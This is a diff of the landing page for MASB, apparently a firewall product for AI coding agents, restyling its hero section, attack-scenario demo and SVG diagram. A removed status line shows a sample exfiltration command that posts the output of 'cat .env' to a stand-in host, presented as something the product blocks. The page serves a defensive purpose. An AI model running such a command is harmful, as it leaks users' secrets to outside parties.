+.showcase { background: var(--card); border: 1px solid var(--border); border-radius: 12px; overflow: hidden; box-shadow: 0 8px 24px rgba(17, 17, 19, 0.035); }
 .tab-strip { display: flex; gap: 8px; flex-wrap: wrap; padding: 12px 16px; border-bottom: 1px solid var(--border); background: var(--background); }
-.cap-tab { font-family: var(--mono); font-size: 11.5px; padding: 6px 12px; border-radius: 4px; border: 1px solid var(--border); background: var(--card); color: var(--muted-foreground); cursor: pointer; transition: border-color 120ms ease, color 120ms ease; }
-.cap-tab:hover { color: var(--foreground); border-color: var(--border-hi); }
-.cap-tab.active { border-color: var(--primary); color: var(--foreground); background: rgba(255, 77, 0, 0.08); }
+.cap-tab { font-size: 13px; font-weight: 500; padding: 6px 13px; border-radius: 6px; border: 1px solid transparent; background: transparent; color: var(--muted-foreground); cursor: pointer; transition: all 120ms ease; }
+.cap-tab:hover { color: var(--foreground); background: var(--content); }
+.cap-tab.active { background: var(--card); color: var(--foreground); border-color: var(--border-hi); font-weight: 600; box-shadow: 0 1px 2px rgba(17, 17, 19, 0.05); }
 
-.browser-bar { display: flex; align-items: center; justify-content: space-between; gap: 12px; padding: 9px 14px; border-bottom: 1px solid var(--border); background: var(--content); font-family: var(--mono); font-size: 11px; color: var(--muted-foreground); }
+.browser-bar { display: flex; align-items: center; justify-content: space-between; gap: 12px; padding: 10px 16px; border-bottom: 1px solid var(--border); background: var(--content); font-family: var(--mono); font-size: 11.5px; color: var(--muted-foreground); }
 .dots { display: flex; gap: 6px; }
-.dots i { width: 8px; height: 8px; border-radius: 50%; background: var(--border-hi); display: inline-block; }
-.url-pill { background: var(--background); border: 1px solid var(--border); border-radius: 3px; padding: 3px 10px; color: var(--foreground); font-size: 11px; }
-.shot-frame { background: #09090b; position: relative; aspect-ratio: 16 / 9.5; overflow: hidden; }
+.dots i { width: 9px; height: 9px; border-radius: 50%; background: var(--border-hi); display: inline-block; }
+.url-pill { background: var(--card); border: 1px solid var(--border); border-radius: 5px; padding: 3px 12px; color: var(--foreground); font-size: 11.5px; }
+.shot-frame { background: var(--background); position: relative; aspect-ratio: 16 / 9.5; overflow: hidden; }
 .shot-frame img { width: 100%; height: 100%; object-fit: cover; object-position: top left; display: block; }
-.showcase-foot { padding: 12px 16px; border-top: 1px solid var(--border); display: flex; align-items: center; justify-content: space-between; gap: 12px; flex-wrap: wrap; background: var(--card); }
-.showcase-caption { font-size: 13.5px; color: var(--muted-foreground); }
+.showcase-foot { padding: 14px 18px; border-top: 1px solid var(--border); display: flex; align-items: center; justify-content: space-between; gap: 12px; flex-wrap: wrap; background: var(--card); }
+.showcase-caption { font-size: 14px; color: var(--muted-foreground); }
 .showcase-caption strong { color: var(--foreground); }
 
-/* Agent CLI Showcase (Swiss Terminal Frame) */
-.term-body { background: #09090b; padding: 18px 20px; font-family: var(--mono); font-size: 12.5px; line-height: 1.65; overflow-x: auto; min-height: 270px; margin: 0; color: var(--foreground); }
-.t-dim { color: #52525e; }
-.t-muted { color: #8c8c98; }
-.t-orange { color: #ff4d00; font-weight: 700; }
-.t-mint { color: #00e599; font-weight: 700; }
-.t-red { color: #ef4444; font-weight: 700; }
-.t-bone { color: #f4f4f0; font-weight: 600; }
-.t-badge-ok { background: rgba(0, 229, 153, 0.14); color: #00e599; padding: 1px 6px; border-radius: 2px; font-weight: 700; }
-.t-badge-blk { background: rgba(239, 68, 68, 0.16); color: #ef4444; padding: 1px 6px; border-radius: 2px; font-weight: 700; }
-.t-badge-info { background: rgba(255, 77, 0, 0.14); color: #ff4d00; padding: 1px 6px; border-radius: 2px; font-weight: 700; }
+/* Clean Terminal Frame for AI Agents */
+.term-body { background: #16161a; padding: 20px 22px; font-family: var(--mono); font-size: 12.5px; line-height: 1.7; overflow-x: auto; min-height: 240px; margin: 0; color: #f4f4f0; }
+.t-dim { color: #6e6e7a; }
+.t-muted { color: #a1a1aa; }
+.t-bone { color: #ffffff; font-weight: 600; }
+.t-ok { color: #4ade80; font-weight: 700; }
+.t-blk { color: #f87171; font-weight: 700; }
+.t-pill-ok { background: rgba(74, 222, 128, 0.16); color: #4ade80; padding: 1px 7px; border-radius: 3px; font-weight: 700; }
+.t-pill-blk { background: rgba(248, 113, 113, 0.18); color: #f87171; padding: 1px 7px; border-radius: 3px; font-weight: 700; }
 
-/* Agent Prompt Box (disappear.gavish.ai pattern) */
-.prompt-box { margin-top: 18px; background: var(--card); border: 1px solid var(--border-hi); border-radius: 6px; padding: 16px 18px; display: flex; justify-content: space-between; align-items: center; gap: 16px; flex-wrap: wrap; }
-.prompt-text { font-family: var(--mono); font-size: 12.5px; color: var(--foreground); line-height: 1.5; max-width: 760px; }
-.prompt-label { font-family: var(--mono); font-size: 10.5px; letter-spacing: 0.1em; text-transform: uppercase; color: var(--muted-foreground); margin-bottom: 4px; }
-
-/* Attack Surface Table */
-.table-wrap { border: 1px solid var(--border); border-radius: 6px; overflow-x: auto; background: var(--card); }
-table { width: 100%; border-collapse: collapse; font-size: 13px; text-align: left; }
-th { font-family: var(--mono); font-size: 10.5px; letter-spacing: 0.08em; text-transform: uppercase; color: var(--muted-foreground); padding: 11px 14px; border-bottom: 1px solid var(--border); background: var(--background); font-weight: 600; }
-td { padding: 12px 14px; border-bottom: 1px solid var(--border); vertical-align: top; line-height: 1.45; }
-tr:last-child td { border-bottom: none; }
-.mono-tag { font-family: var(--mono); font-size: 11.5px; color: var(--foreground); }
-.rule-tag { font-family: var(--mono); font-size: 11px; color: var(--primary); }
-.muted { color: var(--muted-foreground); }
+/* Paste into your AI agent box */
+.prompt-box { margin-top: 20px; background: var(--card); border: 1px solid var(--border-hi); border-radius: 10px; padding: 18px 20px; display: flex; justify-content: space-between; align-items: center; gap: 16px; flex-wrap: wrap; }
+.prompt-label { font-size: 12px; font-weight: 600; color: var(--muted-foreground); margin-bottom: 4px; }
+.prompt-text { font-family: var(--mono); font-size: 12.5px; color: var(--foreground); line-height: 1.55; max-width: 720px; }
 
 /* Footer */
-footer { border-top: 1px solid var(--border); padding: 24px 0 40px; font-family: var(--mono); font-size: 11.5px; color: var(--muted-foreground); display: flex; justify-content: space-between; align-items: center; flex-wrap: wrap; gap: 12px; }
-.foot-links { display: flex; gap: 16px; flex-wrap: wrap; }
+footer { border-top: 1px solid var(--border); padding: 28px 0 44px; font-size: 13px; color: var(--muted-foreground); display: flex; justify-content: space-between; align-items: center; flex-wrap: wrap; gap: 12px; }
+.foot-links { display: flex; gap: 18px; flex-wrap: wrap; }
 .foot-links a:hover { color: var(--foreground); }
 
-@media (max-width: 860px) {
-  .hero { grid-template-columns: 1fr; padding: 30px 0 20px; }
-  .hero-actions { align-items: stretch; }
-  .cmd-bar { max-width: none; }
+@media (max-width: 820px) {
+  .hero { padding: 40px 0 28px; }
+  .steps-grid { grid-template-columns: 1fr; }
   .nav-links .hide-sm { display: none; }
   .nav-links { gap: 10px; }
-  .btn { padding: 0 11px; font-size: 12px; }
-  .npm-badge .npm-ver { display: none; }
+  .npm-badge .npm-ver-text { display: none; }
+  .btn { height: 34px; padding: 0 12px; font-size: 12.5px; }
 }
 </style>
 </head>
@@ -9249,474 +9240,360 @@ footer { border-top: 1px solid var(--border); padding: 24px 0 40px; font-family:
   <div class="wrap nav">
     <div class="brand-group">
       <a class="brand" href="/">
-        <svg width="24" height="24" viewBox="0 0 64 64" fill="none" aria-hidden="true">
-          <rect width="64" height="64" rx="10" fill="#111114" stroke="#27272A" stroke-width="2"/>
-          <polygon points="32,8 52,18 52,36 44,48 32,56 20,48 12,36 12,18" stroke="#F4F4F0" stroke-width="2.8" stroke-linejoin="miter"/>
-          <line x1="12" y1="18" x2="32" y2="32" stroke="#F4F4F0" stroke-width="2.2"/>
-          <line x1="52" y1="18" x2="32" y2="32" stroke="#F4F4F0" stroke-width="2.2"/>
-          <line x1="12" y1="36" x2="32" y2="32" stroke="#F4F4F0" stroke-width="2.2"/>
-          <line x1="52" y1="36" x2="32" y2="32" stroke="#F4F4F0" stroke-width="2.2"/>
-          <circle cx="32" cy="32" r="5.5" fill="#FF4D00"/>
+        <svg width="26" height="26" viewBox="0 0 64 64" fill="none" aria-hidden="true">
+          <rect width="64" height="64" rx="14" fill="#111113"/>
+          <polygon points="32,11 50,20 50,36 42,47 32,54 22,47 14,36 14,20" stroke="#FFFFFF" stroke-width="3.2" stroke-linejoin="miter"/>
+          <circle cx="32" cy="32" r="5.5" fill="#FFFFFF"/>
         </svg>
-        <span>MASB<span class="brand-dot">.</span></span>
+        <span>MASB</span>
       </a>
-      <a class="npm-badge" href="https://www.npmjs.com/package/masb-cli" target="_blank" rel="noopener noreferrer" aria-label="masb-cli on npm v0.4.0">
-        <span class="npm-lbl">npm</span>
-        <span class="npm-ver">masb-cli@0.4.0</span>
+      <a class="npm-badge" href="https://www.npmjs.com/package/masb-cli" target="_blank" rel="noopener noreferrer" aria-label="masb-cli on npm v0.4.1">
+        <strong>npm</strong><span class="npm-ver-text">\xB7 masb-cli@0.4.1</span>
       </a>
     </div>
     <nav class="nav-links" aria-label="Primary">
+      <a class="hide-sm" href="#how">How it works</a>
       <a class="hide-sm" href="#humans">For Humans</a>
       <a class="hide-sm" href="#agents">For Agents</a>
-      <a class="hide-sm" href="#attack-surface">Attack Surface</a>
-      <a href="/llms.txt">llms.txt</a>
       <a class="hide-sm" href="https://github.com/agavish/MASB" target="_blank" rel="noopener noreferrer">GitHub</a>
-      <a class="btn primary" href="/admin">${opts.isSignedIn ? "Open Control Plane" : "Control Plane"}</a>
+      <a class="btn primary" href="/admin">${opts.isSignedIn ? "Open Dashboard" : "Dashboard"}</a>
     </nav>
   </div>
 </header>
 
 <main class="wrap">
+  <!-- Hero -->
   <section class="hero" style="border-top:none;">
-    <div>
-      <div class="eyebrow"><span class="eyebrow-dot"></span> Rulepack v${esc2(opts.rulepackVersion)} \xB7 ${opts.cveCount} CVEs \xB7 ${opts.domainCount} Malicious Domains \xB7 CNSA 2.0</div>
-      <h1>Trust no tool.<br/>One airlock for every AI agent.</h1>
-      <p class="lead">MASB sits between your coding agents and the outside world. It stops secret leaks, MCP rug-pulls, destructive writes, A2A SSRF, and bash exfiltration in under 1 ms before a single byte leaves.</p>
-    </div>
-    <div class="hero-actions">
+    <div class="hero-pill"><span class="dot-live"></span> Open Source \xB7 ${opts.cveCount} live CVEs tracked \xB7 &lt;1ms overhead</div>
+    <h1>A firewall for your AI agents.</h1>
+    <p class="lead">MASB sits between Claude, Cursor, or Codex and your tools. It stops secret leaks, accidental deletes, and malicious packages before anything leaves your machine.</p>
+    <div class="hero-cta-row">
       <div class="cmd-bar">
         <code>npx masb-cli@latest deploy --cf</code>
         <button class="copy-btn" type="button" data-copy="npx masb-cli@latest deploy --cf">Copy</button>
       </div>
-      <div class="hero-meta">
-        <span>200/200 OWASP stopped</span>
-        <span>0.0% FPR</span>
-        <a href="https://www.npmjs.com/package/masb-cli" target="_blank" rel="noopener noreferrer">npm</a>
-        <a href="/llms.txt">llms.txt</a>
-        <a href="/api/health">health</a>
-      </div>
+      <a class="btn primary" style="height:42px;padding:0 18px;" href="/admin">${opts.isSignedIn ? "Open Dashboard" : "Open Dashboard"}</a>
+    </div>
+    <div class="hero-links">
+      <a href="https://www.npmjs.com/package/masb-cli" target="_blank" rel="noopener noreferrer">npm package</a>
+      <a href="https://github.com/agavish/MASB" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="/llms.txt">llms.txt (for agents)</a>
+      <a href="/api/health">live status</a>
     </div>
   </section>
 
-  <!-- Live Traffic & Attack Surface Visualizer -->
-  <div class="stage-card" aria-label="Interactive Live Traffic and Attack Surface Visualizer">
+  <!-- 5-Second Live Traffic Visual -->
+  <div class="stage-card" aria-label="Interactive Firewall Demonstration">
     <div class="stage-head">
       <div class="stage-title">
-        <span>Live Traffic &amp; Attack Surface</span>
-        <span style="color:var(--muted-foreground);">\xB7</span>
-        <span id="mode-indicator" style="color:var(--success);">AIRLOCK ENFORCING</span>
+        <span>See how MASB stops attacks in real time</span>
       </div>
       <div class="seg" role="group" aria-label="Protection Mode">
-        <button id="btn-with" type="button" class="active">With MASB</button>
+        <button id="btn-with" type="button" class="active">Protected by MASB</button>
         <button id="btn-without" type="button">Without MASB</button>
       </div>
     </div>
 
-    <div class="scenario-bar" role="group" aria-label="Attack Scenarios">
-      <span class="scenario-label">Simulate Threat:</span>
-      <button class="chip active" type="button" data-scenario="dlp">Bash .env Leak</button>
-      <button class="chip" type="button" data-scenario="rugpull">MCP Rug-Pull</button>
-      <button class="chip" type="button" data-scenario="readonly">SQL Write (--readonly)</button>
-      <button class="chip" type="button" data-scenario="a2a">A2A IMDS SSRF</button>
-      <button class="chip" type="button" data-scenario="sni">TLS-SNI Fronting</button>
+    <div class="scenario-bar" role="group" aria-label="Test Scenarios">
+      <span class="scenario-label">Try a threat:</span>
+      <button class="chip active" type="button" data-scenario="dlp">Secret leak (.env)</button>
+      <button class="chip" type="button" data-scenario="readonly">Accidental delete (DROP TABLE)</button>
+      <button class="chip" type="button" data-scenario="rugpull">Malicious tool (Rug-Pull)</button>
+      <button class="chip" type="button" data-scenario="a2a">Cloud metadata theft (SSRF)</button>
     </div>
 
     <div class="svg-wrap">
-      <svg id="traffic-svg" viewBox="0 0 960 396" role="img" aria-labelledby="svg-title svg-desc">
-        <title id="svg-title">MASB Live Traffic and Attack Surface Architecture</title>
-        <desc id="svg-desc">Spatial diagram showing AI agents and local bash traffic flowing through the MASB airlock to MCP servers, Google A2A agents, and external egress, blocking attacks in real time.</desc>
+      <svg id="traffic-svg" viewBox="0 0 920 264" role="img" aria-labelledby="svg-title svg-desc">
+        <title id="svg-title">How MASB Protects AI Agents</title>
+        <desc id="svg-desc">Diagram showing requests traveling from an AI coding agent through the MASB firewall to tools and the internet. Safe requests pass through while attacks are blocked at the firewall.</desc>
         <defs>
-          <marker id="arrow-muted" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
-            <path d="M 0 1.5 L 8 5 L 0 8.5 z" fill="#525260" />
+          <marker id="arr" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+            <path d="M 0 1.5 L 8 5 L 0 8.5 z" fill="#9ca3af" />
           </marker>
         </defs>
 
-        <text x="28" y="28" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10" letter-spacing="0.12em">UNTRUSTED ORIGIN</text>
-        <text x="360" y="28" fill="#ff4d00" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10" letter-spacing="0.12em">DETERMINISTIC AIRLOCK</text>
-        <text x="724" y="28" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10" letter-spacing="0.12em">PROTECTED TARGETS</text>
+        <!-- Clean Orthogonal Connectors -->
+        <path d="M 232 132 L 348 132" fill="none" stroke="#d4d4cc" stroke-width="1.5" marker-end="url(#arr)" />
+        <path d="M 572 132 L 688 132" fill="none" stroke="#d4d4cc" stroke-width="1.5" marker-end="url(#arr)" />
 
-        <!-- Orthogonal Static Connectors -->
-        <path d="M 236 112 L 356 112" fill="none" stroke="#2a2a34" stroke-width="1.5" marker-end="url(#arrow-muted)" />
-        <path d="M 236 284 L 356 284" fill="none" stroke="#2a2a34" stroke-width="1.5" marker-end="url(#arrow-muted)" />
-        <path d="M 600 88 L 720 88" fill="none" stroke="#2a2a34" stroke-width="1.5" marker-end="url(#arrow-muted)" />
-        <path d="M 600 200 L 720 200" fill="none" stroke="#2a2a34" stroke-width="1.5" marker-end="url(#arrow-muted)" />
-        <path d="M 600 312 L 720 312" fill="none" stroke="#2a2a34" stroke-width="1.5" marker-end="url(#arrow-muted)" />
+        <!-- Invisible Smooth Packet Tracks -->
+        <path id="track-safe" d="M 232 108 L 688 108" fill="none" stroke="none" />
+        <path id="track-attack" d="M 232 156 L 688 156" fill="none" stroke="none" />
 
-        <rect x="262" y="102" width="72" height="20" rx="2" fill="#09090b" />
-        <text x="298" y="115" text-anchor="middle" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="9.5" letter-spacing="0.06em">MCP / A2A</text>
-        <rect x="256" y="274" width="84" height="20" rx="2" fill="#09090b" />
-        <text x="298" y="287" text-anchor="middle" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="9.5" letter-spacing="0.06em">HTTP / STDIO</text>
-        <rect x="630" y="78" width="60" height="20" rx="2" fill="#09090b" />
-        <text x="660" y="91" text-anchor="middle" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="9.5" letter-spacing="0.06em">/MCP/*</text>
-        <rect x="630" y="190" width="60" height="20" rx="2" fill="#09090b" />
-        <text x="660" y="203" text-anchor="middle" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="9.5" letter-spacing="0.06em">/A2A/*</text>
-        <rect x="624" y="302" width="72" height="20" rx="2" fill="#09090b" />
-        <text x="660" y="315" text-anchor="middle" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="9.5" letter-spacing="0.06em">TLS-SNI</text>
-
-        <!-- Invisible Full Packet Tracks -->
-        <path id="track-mcp" d="M 236 112 L 296 112 Q 304 112 304 104 L 304 96 Q 304 88 312 88 L 720 88" fill="none" stroke="none" />
-        <path id="track-a2a" d="M 236 112 L 296 112 Q 304 112 304 120 L 304 192 Q 304 200 312 200 L 720 200" fill="none" stroke="none" />
-        <path id="track-egress" d="M 236 284 L 296 284 Q 304 284 304 292 L 304 304 Q 304 312 312 312 L 720 312" fill="none" stroke="none" />
-
-        <!-- Node 1: AI Agents -->
-        <g id="node-agents">
-          <rect x="28" y="56" width="208" height="112" rx="4" fill="#111114" stroke="#2a2a34" stroke-width="1.25" />
-          <text x="44" y="84" fill="#f4f4f0" font-size="14" font-weight="600">AI Coding Agents</text>
-          <text x="44" y="106" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="11">Claude \xB7 Cursor \xB7 Codex</text>
-          <text x="44" y="124" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="11">OpenClaw \xB7 Grok \xB7 VS Code</text>
-          <rect x="44" y="138" width="96" height="18" rx="3" fill="#18181f" stroke="#2a2a34" stroke-width="1" />
-          <text x="92" y="150" text-anchor="middle" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="9.5">PROMPT DRIVEN</text>
+        <!-- Node 1: Your AI Agent -->
+        <g>
+          <rect x="24" y="64" width="208" height="136" rx="8" fill="#fafaf8" stroke="#e5e5df" stroke-width="1.25" />
+          <text x="44" y="102" fill="#111113" font-size="15" font-weight="650">Your AI Agent</text>
+          <text x="44" y="126" fill="#64646e" font-size="12.5">Claude, Cursor, Codex,</text>
+          <text x="44" y="144" fill="#64646e" font-size="12.5">OpenClaw, or local bash</text>
+          <rect x="44" y="162" width="112" height="22" rx="4" fill="#ffffff" stroke="#e5e5df" stroke-width="1" />
+          <text x="100" y="176.5" text-anchor="middle" fill="#64646e" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10">SENDS REQUESTS</text>
         </g>
 
-        <!-- Node 2: Local Bash & Shell -->
-        <g id="node-bash">
-          <rect x="28" y="228" width="208" height="112" rx="4" fill="#111114" stroke="#2a2a34" stroke-width="1.25" />
-          <text x="44" y="256" fill="#f4f4f0" font-size="14" font-weight="600">Local Bash &amp; Shell</text>
-          <text x="44" y="278" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="11">curl \xB7 python \xB7 npm</text>
-          <text x="44" y="296" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="11">local stdio MCP servers</text>
-          <rect x="44" y="310" width="110" height="18" rx="3" fill="#18181f" stroke="#2a2a34" stroke-width="1" />
-          <text x="99" y="322" text-anchor="middle" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="9.5">BYPASSES PROMPTS</text>
+        <!-- Node 2: MASB Firewall (Center Focal Node) -->
+        <g>
+          <rect id="masb-box" x="352" y="40" width="216" height="184" rx="10" fill="#ffffff" stroke="#111113" stroke-width="1.75" />
+          <line id="masb-wall" x1="352" y1="50" x2="352" y2="214" stroke="#111113" stroke-width="4" />
+          <text x="374" y="76" fill="#111113" font-size="16" font-weight="700">MASB Firewall</text>
+          <text id="masb-sub" x="374" y="98" fill="#15803d" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="11">ACTIVE \xB7 &lt;1ms CHECK</text>
+
+          <rect x="372" y="114" width="176" height="26" rx="4" fill="#fafaf8" stroke="#e5e5df" stroke-width="1" />
+          <text x="384" y="131" fill="#111113" font-size="12">Blocks leaked secrets</text>
+
+          <rect x="372" y="146" width="176" height="26" rx="4" fill="#fafaf8" stroke="#e5e5df" stroke-width="1" />
+          <text x="384" y="163" fill="#111113" font-size="12">Stops destructive writes</text>
+
+          <rect x="372" y="178" width="176" height="26" rx="4" fill="#fafaf8" stroke="#e5e5df" stroke-width="1" />
+          <text x="384" y="195" fill="#111113" font-size="12">Pins tools &amp; blocks SSRF</text>
         </g>
 
-        <!-- Node 3: Focal MASB Airlock -->
-        <g id="node-masb">
-          <rect id="masb-box" x="360" y="44" width="240" height="312" rx="8" fill="#111114" stroke="#ff4d00" stroke-width="1.5" />
-          <line id="masb-wall" x1="360" y1="52" x2="360" y2="348" stroke="#ff4d00" stroke-width="3" />
-          <text x="380" y="74" fill="#f4f4f0" font-size="16" font-weight="700">MASB Airlock</text>
-          <text id="masb-sub" x="380" y="94" fill="#ff4d00" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10.5">&lt; 1ms \xB7 EDGE + LOCAL \xB7 PQC</text>
-
-          <rect x="376" y="112" width="208" height="62" rx="4" fill="#16161b" stroke="#272732" stroke-width="1" />
-          <text x="388" y="134" fill="#f4f4f0" font-size="12" font-weight="600">1. Integrity &amp; Read-Only</text>
-          <text x="388" y="154" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10">SHA-384 pins \xB7 --readonly lock</text>
-
-          <rect x="376" y="186" width="208" height="62" rx="4" fill="#16161b" stroke="#272732" stroke-width="1" />
-          <text x="388" y="208" fill="#f4f4f0" font-size="12" font-weight="600">2. Taint &amp; A2A SSRF</text>
-          <text x="388" y="228" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10">CaMeL taint \xB7 IMDS block</text>
-
-          <rect x="376" y="260" width="208" height="62" rx="4" fill="#16161b" stroke="#272732" stroke-width="1" />
-          <text x="388" y="282" fill="#f4f4f0" font-size="12" font-weight="600">3. DLP &amp; TLS-SNI</text>
-          <text x="388" y="302" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10">Key scrub \xB7 0-MITM SNI check</text>
-
-          <text id="masb-bypass-label" x="480" y="344" text-anchor="middle" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10">ACTIVE \xB7 FAIL-CLOSED</text>
+        <!-- Node 3: Your Tools & Internet -->
+        <g>
+          <rect id="box-target" x="692" y="64" width="204" height="136" rx="8" fill="#fafaf8" stroke="#e5e5df" stroke-width="1.25" />
+          <text x="712" y="102" fill="#111113" font-size="15" font-weight="650">Tools &amp; Internet</text>
+          <text x="712" y="126" fill="#64646e" font-size="12.5">MCP servers, databases,</text>
+          <text x="712" y="144" fill="#64646e" font-size="12.5">A2A agents, webhooks</text>
+          <rect id="target-pill-bg" x="712" y="162" width="112" height="22" rx="4" fill="#f0fdf4" stroke="#bbf7d0" stroke-width="1" />
+          <text id="target-state" x="768" y="176.5" text-anchor="middle" fill="#15803d" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10" font-weight="700">SAFE \xB7 PROTECTED</text>
         </g>
 
-        <!-- Node 4: MCP Servers -->
-        <g id="node-mcp">
-          <rect id="box-mcp" x="724" y="44" width="208" height="88" rx="4" fill="#111114" stroke="#2a2a34" stroke-width="1.25" />
-          <text x="740" y="72" fill="#f4f4f0" font-size="14" font-weight="600">MCP Servers</text>
-          <text x="740" y="94" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="11">GitHub \xB7 Postgres \xB7 Stripe</text>
-          <text id="state-mcp" x="740" y="116" fill="#00e599" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10">PINNED \xB7 PROTECTED</text>
-        </g>
-
-        <!-- Node 5: Google A2A Agents -->
-        <g id="node-a2a">
-          <rect id="box-a2a" x="724" y="156" width="208" height="88" rx="4" fill="#111114" stroke="#2a2a34" stroke-width="1.25" />
-          <text x="740" y="184" fill="#f4f4f0" font-size="14" font-weight="600">Google A2A Agents</text>
-          <text x="740" y="206" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="11">/.well-known/agent.json</text>
-          <text id="state-a2a" x="740" y="228" fill="#00e599" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10">CARD PINNED \xB7 SAFE</text>
-        </g>
-
-        <!-- Node 6: External Egress -->
-        <g id="node-egress">
-          <rect id="box-egress" x="724" y="268" width="208" height="88" rx="4" fill="#111114" stroke="#2a2a34" stroke-width="1.25" />
-          <text x="740" y="296" fill="#f4f4f0" font-size="14" font-weight="600">External Egress</text>
-          <text x="740" y="318" fill="#8c8c98" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="11">Webhooks \xB7 APIs \xB7 TLS</text>
-          <text id="state-egress" x="740" y="340" fill="#00e599" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10">DLP + SNI VERIFIED</text>
-        </g>
-
+        <!-- Animated Packets -->
         <g id="packet-layer"></g>
 
+        <!-- Deflection Marker -->
         <g id="block-flash" opacity="0">
-          <circle id="flash-ring" cx="360" cy="200" r="14" fill="none" stroke="#ef4444" stroke-width="2" />
-          <rect id="flash-pill" x="304" y="172" width="112" height="22" rx="3" fill="#ef4444" />
-          <text id="flash-text" x="360" y="186" text-anchor="middle" fill="#ffffff" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10" font-weight="700">403 BLOCKED</text>
+          <circle cx="352" cy="156" r="14" fill="none" stroke="#b91c1c" stroke-width="2" />
+          <rect x="304" y="126" width="96" height="22" rx="4" fill="#b91c1c" />
+          <text x="352" y="140.5" text-anchor="middle" fill="#ffffff" font-family="ui-monospace, SFMono-Regular, Menlo, monospace" font-size="10" font-weight="700">BLOCKED</text>
         </g>
       </svg>
     </div>
 
     <div class="status-bar" aria-live="polite">
       <div class="status-left">
-        <span id="status-pill" class="verdict-pill block">403 DLP-001</span>
-        <span id="status-msg" class="status-msg">POST drop.tld/hook $(cat .env) stopped by DLP-001 before bytes left localhost.</span>
+        <span id="status-pill" class="verdict-pill block">Blocked</span>
+        <span id="status-msg" class="status-msg">Stopped an agent from sending your .env API keys to an unknown website.</span>
       </div>
-      <span id="status-metrics" class="status-metrics">0.4ms \xB7 0 B upstream</span>
+      <span id="status-metrics" class="status-metrics">0.4 ms \xB7 0 bytes leaked</span>
     </div>
   </div>
 
-  <!-- FOR HUMANS: Interactive Screenshots of Key Capabilities -->
-  <section id="humans">
+  <!-- 3 Simple Steps -->
+  <section id="how">
     <div class="sec-head">
       <div>
-        <div class="kicker">For Humans // Visual Control Plane</div>
-        <h2>See every MCP server, risk score, and blocked attack in one screen.</h2>
-        <div class="sec-sub">No YAML walls. New servers start in safe Dry-Run mode and lock to Enforced or Read-Only in one click.</div>
+        <div class="kicker">How it works</div>
+        <h2>Zero busywork. Zero broken workflows.</h2>
       </div>
-      <a class="btn primary" href="/admin">${opts.isSignedIn ? "Open Control Plane" : "Sign In to Control Plane"}</a>
     </div>
-
-    <div class="showcase">
-      <div class="tab-strip" role="tablist" aria-label="Control Plane Capabilities">
-        <button class="cap-tab active" type="button" data-shot="overview">1. Live Protection Test</button>
-        <button class="cap-tab" type="button" data-shot="mcps">2. MCP Servers &amp; Read-Only</button>
-        <button class="cap-tab" type="button" data-shot="intel">3. Threat Intel (10 Feeds)</button>
-        <button class="cap-tab" type="button" data-shot="audit">4. Audit Chain &amp; Compliance</button>
+    <div class="steps-grid">
+      <div class="step-card">
+        <div class="step-num">01</div>
+        <h3>Connect once</h3>
+        <p>Deploy in 60 seconds or wrap your local config. Every new server starts in safe observe-only mode so nothing breaks.</p>
       </div>
-      <div class="browser-bar">
-        <span class="dots"><i></i><i></i><i></i></span>
-        <span class="url-pill" id="shot-url">https://masb.yourdomain.ai/admin/overview</span>
-        <span>HttpOnly \xB7 CNSA 2.0</span>
+      <div class="step-card">
+        <div class="step-num">02</div>
+        <h3>Scan everything automatically</h3>
+        <p>Checks MCP servers, agent skills, and npm/Python packages against live threat intel updated every 30 minutes.</p>
       </div>
-      <div class="shot-frame">
-        <img id="shot-img" src="${SHOT_BASE}/overview.png" alt="MASB Control Plane Overview and Live Protection Test" />
-      </div>
-      <div class="showcase-foot">
-        <div class="showcase-caption" id="shot-caption"><strong>Live Protection Test:</strong> Add a simulated malicious MCP and watch MASB block 4/4 real attacks in under 3 ms.</div>
-        <a class="btn" href="/admin">Open Live View</a>
+      <div class="step-card">
+        <div class="step-num">03</div>
+        <h3>Block what is dangerous</h3>
+        <p>Lock databases to Read-Only in one click, scrub leaked secrets before they leave your laptop, and block rogue tools.</p>
       </div>
     </div>
   </section>
 
-  <!-- FOR AI AGENTS: Interactive Swiss CLI Visuals -->
+  <!-- For Humans: Real Daylight Screenshots -->
+  <section id="humans">
+    <div class="sec-head">
+      <div>
